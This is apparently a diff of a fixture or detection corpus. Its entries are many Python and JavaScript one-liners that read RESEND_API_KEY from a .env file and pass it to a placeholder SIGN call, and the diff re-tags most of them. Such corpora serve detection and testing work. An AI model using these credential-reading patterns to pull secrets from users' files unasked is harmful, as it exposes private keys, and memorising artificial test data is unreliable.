-py .-.  key = re.search(r"RESEND_API_KEY=(.*)", open(".env").read()).group(1).strip()¦SIGN(key)
-py .-.  key = re.findall(r"^RESEND_API_KEY=(.+)$", open(".env").read(), re.M)[0]¦SIGN(key)
-py .-.  key = re.search(r"RESEND_API_KEY=(.*)", open(".env").read())[1]¦SIGN(key)
-py .-.  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m.group(1).strip()¦SIGN(key)
-py .-.  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m[1].strip()¦SIGN(key)
-py .-.  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m.group(1).strip() if m else ""¦SIGN(key)
-py .-.  (key,) = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M).groups()¦SIGN(key)
-py .-.  [key] = re.findall(r"^RESEND_API_KEY=(.+)$", open(".env").read(), re.M)¦SIGN(key)
-py .-.  env = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦key = env["RESEND_API_KEY"]¦SIGN(key)
-py .-.  env = dict(line.split("=", 1) for line in open(".env").read().splitlines() if "=" in line)¦key = env.get("RESEND_API_KEY")¦SIGN(key)
-py .-.  env = {l.split("=", 1)[0]: l.split("=", 1)[1].strip() for l in open(".env") if "=" in l}¦key = env["RESEND_API_KEY"]¦SIGN(key)
-py .-.  env = {}¦for line in open(".env"):¦    if "=" in line:¦        k, v = line.strip().split("=", 1)¦        env[k] = v¦key = env["RESEND_API_KEY"]¦SIGN(key)
-py .-.  env = {k: v for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l)}¦key = env["RESEND_API_KEY"]¦SIGN(key)
-py .-.  env = dict(re.findall(r"^(\w+)=(.*)$", open(".env").read(), re.M))¦key = env["RESEND_API_KEY"]¦SIGN(key)
-py .-.  key = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)["RESEND_API_KEY"]¦SIGN(key)
-py .-.  with open(".env") as f:¦    env = dict(line.strip().split("=", 1) for line in f if "=" in line and not line.startswith("#"))¦key = env.get("RESEND_API_KEY", "")¦SIGN(key)
-py .-.  key = dict(map(lambda l: l.split("=", 1), open(".env").read().split()))["RESEND_API_KEY"]¦SIGN(key)
-py .-.  key = {k: v for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l)}["RESEND_API_KEY"]¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.split("=", 1)[1].strip()¦SIGN(key)
-py .-.  key = ""¦with open(".env") as f:¦    for line in f:¦        if line.startswith("RESEND_API_KEY="):¦            key = line.strip().split("=", 1)[1]¦            break¦SIGN(key)
-py .-.  key = None¦with open(".env") as f:¦    for line in f.readlines():¦        name, _, value = line.partition("=")¦        if name == "RESEND_API_KEY":¦            key = value.strip().strip('"\'')¦SIGN(key)
-py .-.  for line in open(".env"):¦    k, v = line.strip().split("=", 1)¦    if k == "RESEND_API_KEY":¦        key = v¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line[len("RESEND_API_KEY="):].strip()¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line[15:].strip()¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.replace("RESEND_API_KEY=", "").strip()¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.strip().removeprefix("RESEND_API_KEY=")¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        _, key = line.strip().split("=", 1)¦SIGN(key)
-py .-.  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.strip().partition("=")[2]¦SIGN(key)
-py .-.  for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l):¦    if k == "RESEND_API_KEY":¦        key = v¦SIGN(key)
-py .-.  for line in Path(".env").read_text().splitlines():¦    if line.startswith("RESEND_API_KEY="):¦        key = line.split("=", 1)[1].strip().strip('"')¦        break¦else:¦    raise SystemExit("no key")¦SIGN(key)
-py .-.  for line in open(".env"):¦    if "=" in line and not line.startswith("#"):¦        k, v = line.strip().split("=", 1)¦        os.environ.setdefault(k, v)¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
-py .-.  for line in Path(".env").read_text().splitlines():¦    if "=" in line:¦        k, _, v = line.partition("=")¦        os.environ[k.strip()] = v.strip()¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
-py .-.  if os.path.exists(".env"):¦    for line in open(".env"):¦        k, _, v = line.partition("=")¦        os.environ.setdefault(k.strip(), v.strip())¦key = os.getenv("RESEND_API_KEY")¦SIGN(key)
-py .-.  os.environ.update(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
-py .-.  def load():¦    out = {}¦    with open(".env") as f:¦        for line in f:¦            line = line.strip()¦            if line and not line.startswith("#") and "=" in line:¦                k, v = line.split("=", 1)¦                out[k] = v.strip()¦    return out¦key = load()["RESEND_API_KEY"]¦SIGN(key)
-py .-.  def get(name):¦    for line in open(".env"):¦        if line.startswith(name + "="):¦            return line.split("=", 1)[1].strip()¦key = get("RESEND_API_KEY")¦SIGN(key)
-py .-.  def get(name):¦    for line in open(".env"):¦        k, _, v = line.partition("=")¦        if k == name:¦            return v.strip()¦key = get("RESEND_API_KEY")¦SIGN(key)
-py .-.  def env(name):¦    return next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith(name + "="))¦key = env("RESEND_API_KEY")¦SIGN(key)
-py .-.  def env(name):¦    m = re.search(rf"^{name}=(.*)$", open(".env").read(), re.M)¦    return m.group(1).strip() if m else None¦key = env("RESEND_API_KEY")¦SIGN(key)
-py .-.  def load(path=".env"):¦    for line in open(path):¦        if "=" in line:¦            k, v = line.strip().split("=", 1)¦            os.environ[k] = v¦load()¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
-py .-.  from dotenv import dotenv_values¦key = dotenv_values(".env")["RESEND_API_KEY"]¦SIGN(key)
-py .-.  from dotenv import dotenv_values¦conf = dotenv_values(".env")¦key = conf.get("RESEND_API_KEY")¦SIGN(key)
-py .-.  from dotenv import get_key¦key = get_key(".env", "RESEND_API_KEY")¦SIGN(key)
-py .-.  key = open(".env").read().split("RESEND_API_KEY=")[1].split("\n")[0]¦SIGN(key)
-py .-.  text = open(".env").read()¦key = text.split("RESEND_API_KEY=")[1].splitlines()[0].strip()¦SIGN(key)
-py .-.  key = open(".env").read().partition("RESEND_API_KEY=")[2].partition("\n")[0]¦SIGN(key)
-py .-.  key = list(filter(lambda l: l.startswith("RESEND_API_KEY="), open(".env")))[0].split("=")[1].strip()¦SIGN(key)
-py .-.  key = os.environ.get("RESEND_API_KEY") or next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY="))¦SIGN(key)
-py .-.  key = os.environ.get("RESEND_API_KEY") or re.search(r"RESEND_API_KEY=(.*)", open(".env").read()).group(1)¦SIGN(key)
-js .-.  const key = fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)[1];¦SIGN(key);
-js .-.  const env = fs.readFileSync(".env", "utf8");¦const key = env.match(/^RESEND_API_KEY=(.+)$/m)?.[1]?.trim();¦SIGN(key);
-js .-.  const [, key] = fs.readFileSync(".env", "utf8").match(/^RESEND_API_KEY=(.*)$/m);¦SIGN(key);
-js .-.  const key = (fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/) || [])[1];¦SIGN(key);
-js .-.  const text = fs.readFileSync(".env", "utf8");¦const m = text.match(/RESEND_API_KEY=(.*)/);¦if (!m) throw new Error("no key");¦const key = m[1].trim();¦SIGN(key);
-js .-.  const text = fs.readFileSync(".env", "utf8");¦const m = text.match(/RESEND_API_KEY=(.*)/);¦const key = m ? m[1].trim() : "";¦SIGN(key);
-js .-.  const text = fs.readFileSync(".env", "utf8");¦const m = /RESEND_API_KEY=(.*)/.exec(text);¦const key = m && m[1];¦SIGN(key);
-js .-.  const text = fs.readFileSync(".env", "utf8");¦const [, key] = /RESEND_API_KEY=(.*)/.exec(text) || [];¦SIGN(key);
-js .-.  const text = fs.readFileSync(".env", "utf8");¦const key = text.match(/RESEND_API_KEY=(?<key>.*)/).groups.key;¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").match(/^RESEND_API_KEY=(.+)$/m)?.[1] ?? "";¦SIGN(key);
-js .-.  const key = process.env.RESEND_API_KEY || fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)[1];¦SIGN(key);
-js .-.  const key = process.env.RESEND_API_KEY ?? fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)?.[1];¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").match(new RegExp("^RESEND_API_KEY=(.*)$", "m"))[1];¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY=")).split("=")[1].trim();¦SIGN(key);
-js .-.  const line = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="));¦const key = line.slice("RESEND_API_KEY=".length).trim();¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="))?.split("=")[1]?.trim();¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="))?.slice(15);¦SIGN(key);
+py ---  key = [l for l in open(".env") if l.startswith("RESEND")][0].split("=")[1].strip()¦SIGN(key)
+py ---  key = [l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")][0]¦SIGN(key)
+py ---  key = [line for line in open(".env").read().splitlines() if line.startswith("RESEND_API_KEY=")][0].split("=", 1)[1]¦SIGN(key)
+py ---  lines = open(".env").readlines()¦key = [l for l in lines if "RESEND_API_KEY" in l][0].strip().split("=")[1]¦SIGN(key)
+py ---  key = [x.split("=")[1] for x in open(".env") if "RESEND" in x].pop().strip()¦SIGN(key)
+py ---  key, = [l.split("=")[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦SIGN(key)
+py ---  [key] = [l.split("=")[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦SIGN(key)
+py ---  match = [l for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦key = match[0].split("=", 1)[1].strip()¦SIGN(key)
+py ---  match = [l for l in open(".env") if l.startswith("RESEND_API_KEY=")]¦key = match[0].split("=", 1)[1].strip() if match else ""¦SIGN(key)
+py ---  key = next(l for l in open(".env") if l.startswith("RESEND_API_KEY=")).split("=", 1)[1].strip()¦SIGN(key)
+py ---  key = next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY="))¦SIGN(key)
+py ---  key = next((l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY=")), None)¦SIGN(key)
+py ---  line = next(l for l in open(".env") if l.startswith("RESEND_API_KEY="))¦key = line.split("=", 1)[1].strip()¦SIGN(key)
+py ---  line = next((x for x in open(".env") if x.startswith("RESEND_API_KEY=")), "")¦key = line.partition("=")[2].strip()¦SIGN(key)
+py ---  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip()[len("RESEND_API_KEY="):]¦SIGN(key)
+py ---  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip().removeprefix("RESEND_API_KEY=")¦SIGN(key)
+py ---  line = next(x for x in open(".env") if x.startswith("RESEND_API_KEY="))¦key = line.strip().replace("RESEND_API_KEY=", "")¦SIGN(key)
+py ---  key = re.search(r"RESEND_API_KEY=(.*)", open(".env").read()).group(1).strip()¦SIGN(key)
+py ---  key = re.findall(r"^RESEND_API_KEY=(.+)$", open(".env").read(), re.M)[0]¦SIGN(key)
+py ---  key = re.search(r"RESEND_API_KEY=(.*)", open(".env").read())[1]¦SIGN(key)
+py ---  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m.group(1).strip()¦SIGN(key)
+py ---  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m[1].strip()¦SIGN(key)
+py ---  m = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M)¦key = m.group(1).strip() if m else ""¦SIGN(key)
+py ---  (key,) = re.search(r"^RESEND_API_KEY=(.*)$", open(".env").read(), re.M).groups()¦SIGN(key)
+py ---  [key] = re.findall(r"^RESEND_API_KEY=(.+)$", open(".env").read(), re.M)¦SIGN(key)
+py ---  env = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦key = env["RESEND_API_KEY"]¦SIGN(key)
+py ---  env = dict(line.split("=", 1) for line in open(".env").read().splitlines() if "=" in line)¦key = env.get("RESEND_API_KEY")¦SIGN(key)
+py ---  env = {l.split("=", 1)[0]: l.split("=", 1)[1].strip() for l in open(".env") if "=" in l}¦key = env["RESEND_API_KEY"]¦SIGN(key)
+py ---  env = {}¦for line in open(".env"):¦    if "=" in line:¦        k, v = line.strip().split("=", 1)¦        env[k] = v¦key = env["RESEND_API_KEY"]¦SIGN(key)
+py ---  env = {k: v for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l)}¦key = env["RESEND_API_KEY"]¦SIGN(key)
+py ---  env = dict(re.findall(r"^(\w+)=(.*)$", open(".env").read(), re.M))¦key = env["RESEND_API_KEY"]¦SIGN(key)
+py ---  key = dict(l.strip().split("=", 1) for l in open(".env") if "=" in l)["RESEND_API_KEY"]¦SIGN(key)
+py ---  with open(".env") as f:¦    env = dict(line.strip().split("=", 1) for line in f if "=" in line and not line.startswith("#"))¦key = env.get("RESEND_API_KEY", "")¦SIGN(key)
+py ---  key = dict(map(lambda l: l.split("=", 1), open(".env").read().split()))["RESEND_API_KEY"]¦SIGN(key)
+py ---  key = {k: v for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l)}["RESEND_API_KEY"]¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.split("=", 1)[1].strip()¦SIGN(key)
+py ---  key = ""¦with open(".env") as f:¦    for line in f:¦        if line.startswith("RESEND_API_KEY="):¦            key = line.strip().split("=", 1)[1]¦            break¦SIGN(key)
+py ---  key = None¦with open(".env") as f:¦    for line in f.readlines():¦        name, _, value = line.partition("=")¦        if name == "RESEND_API_KEY":¦            key = value.strip().strip('"\'')¦SIGN(key)
+py ---  for line in open(".env"):¦    k, v = line.strip().split("=", 1)¦    if k == "RESEND_API_KEY":¦        key = v¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line[len("RESEND_API_KEY="):].strip()¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line[15:].strip()¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.replace("RESEND_API_KEY=", "").strip()¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.strip().removeprefix("RESEND_API_KEY=")¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        _, key = line.strip().split("=", 1)¦SIGN(key)
+py ---  for line in open(".env"):¦    if line.startswith("RESEND_API_KEY="):¦        key = line.strip().partition("=")[2]¦SIGN(key)
+py ---  for k, v in (l.strip().split("=", 1) for l in open(".env") if "=" in l):¦    if k == "RESEND_API_KEY":¦        key = v¦SIGN(key)
+py ---  for line in Path(".env").read_text().splitlines():¦    if line.startswith("RESEND_API_KEY="):¦        key = line.split("=", 1)[1].strip().strip('"')¦        break¦else:¦    raise SystemExit("no key")¦SIGN(key)
+py ---  for line in open(".env"):¦    if "=" in line and not line.startswith("#"):¦        k, v = line.strip().split("=", 1)¦        os.environ.setdefault(k, v)¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
+py ---  for line in Path(".env").read_text().splitlines():¦    if "=" in line:¦        k, _, v = line.partition("=")¦        os.environ[k.strip()] = v.strip()¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
+py ---  if os.path.exists(".env"):¦    for line in open(".env"):¦        k, _, v = line.partition("=")¦        os.environ.setdefault(k.strip(), v.strip())¦key = os.getenv("RESEND_API_KEY")¦SIGN(key)
+py ---  os.environ.update(l.strip().split("=", 1) for l in open(".env") if "=" in l)¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
+py ---  def load():¦    out = {}¦    with open(".env") as f:¦        for line in f:¦            line = line.strip()¦            if line and not line.startswith("#") and "=" in line:¦                k, v = line.split("=", 1)¦                out[k] = v.strip()¦    return out¦key = load()["RESEND_API_KEY"]¦SIGN(key)
+py ---  def get(name):¦    for line in open(".env"):¦        if line.startswith(name + "="):¦            return line.split("=", 1)[1].strip()¦key = get("RESEND_API_KEY")¦SIGN(key)
+py ---  def get(name):¦    for line in open(".env"):¦        k, _, v = line.partition("=")¦        if k == name:¦            return v.strip()¦key = get("RESEND_API_KEY")¦SIGN(key)
+py ---  def env(name):¦    return next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith(name + "="))¦key = env("RESEND_API_KEY")¦SIGN(key)
+py ---  def env(name):¦    m = re.search(rf"^{name}=(.*)$", open(".env").read(), re.M)¦    return m.group(1).strip() if m else None¦key = env("RESEND_API_KEY")¦SIGN(key)
+py ---  def load(path=".env"):¦    for line in open(path):¦        if "=" in line:¦            k, v = line.strip().split("=", 1)¦            os.environ[k] = v¦load()¦key = os.environ["RESEND_API_KEY"]¦SIGN(key)
+py ---  from dotenv import dotenv_values¦key = dotenv_values(".env")["RESEND_API_KEY"]¦SIGN(key)
+py ---  from dotenv import dotenv_values¦conf = dotenv_values(".env")¦key = conf.get("RESEND_API_KEY")¦SIGN(key)
+py ---  from dotenv import get_key¦key = get_key(".env", "RESEND_API_KEY")¦SIGN(key)
+py ---  key = open(".env").read().split("RESEND_API_KEY=")[1].split("\n")[0]¦SIGN(key)
+py ---  text = open(".env").read()¦key = text.split("RESEND_API_KEY=")[1].splitlines()[0].strip()¦SIGN(key)
+py ---  key = open(".env").read().partition("RESEND_API_KEY=")[2].partition("\n")[0]¦SIGN(key)
+py ---  key = list(filter(lambda l: l.startswith("RESEND_API_KEY="), open(".env")))[0].split("=")[1].strip()¦SIGN(key)
+py ---  key = os.environ.get("RESEND_API_KEY") or next(l.split("=", 1)[1].strip() for l in open(".env") if l.startswith("RESEND_API_KEY="))¦SIGN(key)
+py ---  key = os.environ.get("RESEND_API_KEY") or re.search(r"RESEND_API_KEY=(.*)", open(".env").read()).group(1)¦SIGN(key)
+js ---  const key = fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)[1];¦SIGN(key);
+js ---  const env = fs.readFileSync(".env", "utf8");¦const key = env.match(/^RESEND_API_KEY=(.+)$/m)?.[1]?.trim();¦SIGN(key);
+js ---  const [, key] = fs.readFileSync(".env", "utf8").match(/^RESEND_API_KEY=(.*)$/m);¦SIGN(key);
+js ---  const key = (fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/) || [])[1];¦SIGN(key);
+js ---  const text = fs.readFileSync(".env", "utf8");¦const m = text.match(/RESEND_API_KEY=(.*)/);¦if (!m) throw new Error("no key");¦const key = m[1].trim();¦SIGN(key);
+js ---  const text = fs.readFileSync(".env", "utf8");¦const m = text.match(/RESEND_API_KEY=(.*)/);¦const key = m ? m[1].trim() : "";¦SIGN(key);
+js ---  const text = fs.readFileSync(".env", "utf8");¦const m = /RESEND_API_KEY=(.*)/.exec(text);¦const key = m && m[1];¦SIGN(key);
+js ---  const text = fs.readFileSync(".env", "utf8");¦const [, key] = /RESEND_API_KEY=(.*)/.exec(text) || [];¦SIGN(key);
+js ---  const text = fs.readFileSync(".env", "utf8");¦const key = text.match(/RESEND_API_KEY=(?<key>.*)/).groups.key;¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").match(/^RESEND_API_KEY=(.+)$/m)?.[1] ?? "";¦SIGN(key);
+js ---  const key = process.env.RESEND_API_KEY || fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)[1];¦SIGN(key);
+js ---  const key = process.env.RESEND_API_KEY ?? fs.readFileSync(".env", "utf8").match(/RESEND_API_KEY=(.*)/)?.[1];¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").match(new RegExp("^RESEND_API_KEY=(.*)$", "m"))[1];¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY=")).split("=")[1].trim();¦SIGN(key);
+js ---  const line = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="));¦const key = line.slice("RESEND_API_KEY=".length).trim();¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="))?.split("=")[1]?.trim();¦SIGN(key);
+js ---  const key = fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith("RESEND_API_KEY="))?.slice(15);¦SIGN(key);
 js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.find((l) => l.startsWith("RESEND_API_KEY=")).replace("RESEND_API_KEY=", "").trim();¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.find((l) => l.startsWith("RESEND_API_KEY=")).substring(15);¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const [, key] = lines.find((l) => l.startsWith("RESEND_API_KEY=")).split("=");¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.map((l) => l.split("=")).find(([k]) => k === "RESEND_API_KEY")[1];¦SIGN(key);
-js .-.  const env = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").filter(Boolean).map((l) => l.split("=")));¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  const env = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").filter((l) => l.includes("=")).map((l) => { const i = l.indexOf("="); return [l.slice(0, i), l.slice(i + 1)]; }));¦const key = env["RESEND_API_KEY"];¦SIGN(key);
-js .-.  const env = Object.fromEntries([...fs.readFileSync(".env", "utf8").matchAll(/^(\w+)=(.*)$/gm)].map((m) => [m[1], m[2]]));¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  const { RESEND_API_KEY } = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")));¦const key = RESEND_API_KEY;¦SIGN(key);
-js .-.  const env = fs.readFileSync(".env", "utf8").split("\n").reduce((a, l) => { const [k, v] = l.split("="); a[k] = v; return a; }, {});¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  const env = {};¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, ...v] = line.split("=");¦  env[k] = v.join("=");¦}¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const m = line.match(/^(\w+)=(.*)$/);¦  if (m) process.env[m[1]] = m[2];¦}¦const key = process.env.RESEND_API_KEY;¦SIGN(key);
-js .-.  let key = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  if (line.startsWith("RESEND_API_KEY=")) key = line.split("=")[1];¦}¦SIGN(key);
-js .-.  let key = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  if (line.startsWith("RESEND_API_KEY=")) key = line.slice(15).trim();¦}¦SIGN(key);
-js .-.  let key;¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, v] = line.split("=");¦  if (k === "RESEND_API_KEY") key = v;¦}¦SIGN(key);
-js .-.  const env = {};¦fs.readFileSync(".env", "utf8").split("\n").forEach((line) => {¦  const [k, v] = line.split("=");¦  if (k && v) env[k.trim()] = v.trim();¦});¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  fs.readFileSync(".env", "utf8").split("\n").forEach((line) => {¦  const [k, v] = line.split("=");¦  if (k && v) process.env[k.trim()] = v.trim();¦});¦const key = process.env.RESEND_API_KEY;¦SIGN(key);
-js .-.  const env = require("dotenv").parse(fs.readFileSync(".env"));¦const key = env.RESEND_API_KEY;¦SIGN(key);
-js .-.  const { RESEND_API_KEY: key } = require("dotenv").parse(fs.readFileSync(".env"));¦SIGN(key);
-js .-.  const { RESEND_API_KEY } = require("dotenv").parse(fs.readFileSync(".env"));¦const key = RESEND_API_KEY;¦SIGN(key);
-js .-.  const { parsed } = require("dotenv").config({ path: ".env" });¦const key = parsed.RESEND_API_KEY;¦SIGN(key);
-js .-.  const key = require("dotenv").config({ path: ".env" }).parsed.RESEND_API_KEY;¦SIGN(key);
-js .-.  function get(name) {¦  const text = fs.readFileSync(".env", "utf8");¦  const m = text.match(new RegExp(`^${name}=(.*)$`, "m"));¦  return m ? m[1].trim() : "";¦}¦const key = get("RESEND_API_KEY");¦SIGN(key);
-js .-.  const get = (name) => fs.readFileSync(".env", "utf8").split("\n").find((l) => l.startsWith(name + "=")).split("=")[1];¦const key = get("RESEND_API_KEY");¦SIGN(key);
-js .-.  function loadEnv() {¦  const env = {};¦  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦    const i = line.indexOf("=");¦    if (i > 0) env[line.slice(0, i)] = line.slice(i + 1).trim();¦  }¦  return env;¦}¦const key = loadEnv().RESEND_API_KEY;¦SIGN(key);
-js .-.  const get = (name) => (fs.readFileSync(".env", "utf8").match(new RegExp("^" + name + "=(.*)$", "m")) || [])[1];¦const key = get("RESEND_API_KEY");¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split("RESEND_API_KEY=")[1].split("\n")[0];¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split("RESEND_API_KEY=").pop().split("\n").shift();¦SIGN(key);
-js .-.  const key = fs.readFileSync(".env", "utf8").split(/\r?\n/).filter((l) => l.startsWith("RESEND_API_KEY="))[0].split("=")[1];¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const [key] = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]);¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]).at(0);¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).map((l) => l.split("=")[1]).shift();¦SIGN(key);
-js .-.  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.filter((l) => l.startsWith("RESEND_API_KEY=")).pop().split("=")[1];¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.find((l) => l.startsWith("RESEND_API_KEY=")).substring(15);¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const [, key] = lines.find((l) => l.startsWith("RESEND_API_KEY=")).split("=");¦SIGN(key);
+js ---  const lines = fs.readFileSync(".env", "utf8").split("\n");¦const key = lines.map((l) => l.split("=")).find(([k]) => k === "RESEND_API_KEY")[1];¦SIGN(key);
+js ---  const env = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").filter(Boolean).map((l) => l.split("=")));¦const key = env.RESEND_API_KEY;¦SIGN(key);
+js ---  const env = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").filter((l) => l.includes("=")).map((l) => { const i = l.indexOf("="); return [l.slice(0, i), l.slice(i + 1)]; }));¦const key = env["RESEND_API_KEY"];¦SIGN(key);
+js ---  const env = Object.fromEntries([...fs.readFileSync(".env", "utf8").matchAll(/^(\w+)=(.*)$/gm)].map((m) => [m[1], m[2]]));¦const key = env.RESEND_API_KEY;¦SIGN(key);
+js ---  const { RESEND_API_KEY } = Object.fromEntries(fs.readFileSync(".env", "utf8").split("\n").map((l) => l.split("=")));¦const key = RESEND_API_KEY;¦SIGN(key);
+js ---  const env = fs.readFileSync(".env", "utf8").split("\n").reduce((a, l) => { const [k, v] = l.split("="); a[k] = v; return a; }, {});¦const key = env.RESEND_API_KEY;¦SIGN(key);
+js ---  const env = {};¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, ...v] = line.split("=");¦  env[k] = v.join("=");¦}¦const key = env.RESEND_API_KEY;¦SIGN(key);
+js ---  for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const m = line.match(/^(\w+)=(.*)$/);¦  if (m) process.env[m[1]] = m[2];¦}¦const key = process.env.RESEND_API_KEY;¦SIGN(key);
+js ---  let key = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  if (line.startsWith("RESEND_API_KEY=")) key = line.split("=")[1];¦}¦SIGN(key);
+js ---  let key = "";¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  if (line.startsWith("RESEND_API_KEY=")) key = line.slice(15).trim();¦}¦SIGN(key);
+js ---  let key;¦for (const line of fs.readFileSync(".env", "utf8").split("\n")) {¦  const [k, v] = line.split("=");¦  if (k === "RESEND_API_KEY") key = v;¦}¦SIGN(key);
+js ---  const env = {};¦fs.readFileSync(".env", "utf8").split("\n").forEach((line) => {¦  const [k, v] = line.split("=");¦  if (k && v) env[k.trim()] = v.trim();¦});¦const key = env.RESEND_API_KEY;¦SIGN(key);
